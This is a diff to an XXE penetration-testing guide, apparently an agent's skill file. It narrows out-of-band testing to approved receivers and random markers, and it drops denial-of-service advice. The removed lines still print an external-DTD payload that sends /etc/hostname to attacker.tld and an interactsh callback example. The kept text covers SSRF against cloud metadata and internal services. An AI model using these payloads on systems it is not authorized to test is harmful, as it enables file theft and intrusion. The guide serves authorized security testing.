@@ -6,14 +6,13 @@ description: XXE testing for external entity injection, file disclosure, and SSR
 
 # XXE
 
-XML External Entity injection is a parser-level failure that enables local file reads, SSRF to internal control planes, denial-of-service via entity expansion, and in some stacks, code execution through XInclude/XSLT or language-specific wrappers. Treat every XML input as untrusted until the parser is proven hardened.
+XML External Entity injection is a parser-level failure that enables local file reads, SSRF to internal control planes, and in some stacks, code execution through XInclude/XSLT or language-specific wrappers. Treat every XML input as untrusted until the parser is proven hardened.
 
 ## Attack Surface
 
 **Capabilities**
 - File disclosure: read server files and configuration
 - SSRF: reach metadata services, internal admin panels, service ports
-- DoS: entity expansion (billion laughs), external resource amplification
 
 **Injection Surfaces**
 - REST/SOAP/SAML/XML-RPC, file uploads (SVG, Office)
@@ -48,11 +47,11 @@ XML External Entity injection is a parser-level failure that enables local file 
 
 ### OAST
 
-- Blind XXE via parameter entities and external DTDs; confirm with DNS/HTTP callbacks
-- Encode data into request paths/parameters to exfiltrate small secrets (hostnames, tokens)
-- Use `interactsh-client -v` for the callback domain. Reference it as the
-  external DTD host (e.g. `<!ENTITY % ex SYSTEM "http://xyz.oast.fun/x.dtd">`)
-  and read the DNS/HTTP hit on the interactsh stdout.
+- Blind XXE via parameter entities and external DTDs shows as a DNS/HTTP callback. Send one only if the signed rules name
+  a receiver, and only to it. Never use a public callback service
+- Without a receiver, use an error that names the path, or an entity that points to a closed port against one that points
+  to an open port on a host in scope
+- Send a random marker, never file content or a token
 
 ### Timing
 
@@ -87,15 +86,9 @@ XML External Entity injection is a parser-level failure that enables local file 
 ### OOB Parameter Entity
 
 ```xml
-<!DOCTYPE x [<!ENTITY % dtd SYSTEM "http://attacker.tld/evil.dtd"> %dtd;]>
+<!DOCTYPE x [<!ENTITY % dtd SYSTEM "http://<receiver>/<marker>.dtd"> %dtd;]>
 ```
-
-evil.dtd:
-```xml
-<!ENTITY % f SYSTEM "file:///etc/hostname">
-<!ENTITY % e "<!ENTITY &#x25; exfil SYSTEM 'http://%f;.attacker.tld/'>">
-%e; %exfil;
-```
+Only to a receiver the signed rules name. The fetch is the proof; read no file through it.
 
 ## Key Vulnerabilities
 
@@ -146,7 +139,7 @@ Targets: transform endpoints, reporting engines (XSLT/Jasper/FOP), xml-styleshee
 
 **Network Controls**
 - If network blocked but filesystem readable, pivot to local file disclosure
-- If files blocked but network open, pivot to SSRF/OAST
+- If files blocked but network open, pivot to SSRF
 
 ## Special Contexts
 
@@ -180,7 +173,7 @@ Targets: transform endpoints, reporting engines (XSLT/Jasper/FOP), xml-styleshee
 
 1. **Inventory consumers** - Endpoints, upload parsers, background jobs, CLI tools, converters, third-party SDKs
 2. **Capability probes** - Does parser accept DOCTYPE? Resolve external entities? Allow network access? Support XInclude/XSLT?
-3. **Establish oracle** - Error shape, length/ETag diffs, OAST callbacks
+3. **Establish oracle** - Error shape, length/ETag diffs
 4. **Escalate** - Targeted file/SSRF payloads
 5. **Validate parity** - Same parser options must hold across REST, SOAP, SAML, file uploads, and background jobs
 
@@ -188,7 +181,7 @@ Targets: transform endpoints, reporting engines (XSLT/Jasper/FOP), xml-styleshee
 
 1. Provide a minimal payload proving parser capability (DOCTYPE/XInclude/XSLT)
 2. Demonstrate controlled access (file path or internal URL) with reproducible evidence
-3. Confirm blind channels with OAST and correlate to the triggering request
+3. Confirm blind channels by error or timing, and correlate to the triggering request
 4. Show cross-channel consistency (e.g., same behavior in upload and SOAP paths)
 5. Bound impact: exact files/data reached or internal targets proven
 
@@ -203,17 +196,16 @@ Targets: transform endpoints, reporting engines (XSLT/Jasper/FOP), xml-styleshee
 
 - Disclosure of credentials/keys/configs, code, and environment secrets
 - Access to cloud metadata/token services and internal admin panels
-- Denial of service via entity expansion or slow external resources
 - Code execution via XSLT/expect:// in insecure stacks
 
 ## Pro Tips
 
-1. Prefer OAST first; it is the quietest confirmation in production-like paths
+1. Start with a harmless internal entity (`<!ENTITY a "zq7">`): it shows whether entities resolve at all
 2. When content is sanitized, use error-based and length/ETag diffs
 3. Probe XInclude/XSLT; they often remain enabled after entity resolution is disabled
 4. Aim SSRF at internal well-known ports (kubelet, Docker, Redis, metadata) before public hosts
 5. In uploads, repackage OOXML/SVG rather than standalone XML; many apps parse these implicitly
-6. Keep payloads minimal; avoid noisy billion-laughs unless specifically testing DoS
+6. Keep payloads minimal, without nested or recursive entities
 7. Test background processors separately; they often use different parser settings
 8. Validate parser options in code/config; do not rely on WAFs to block DOCTYPE
 9. Combine with path traversal and deserialization where XML touches downstream systems
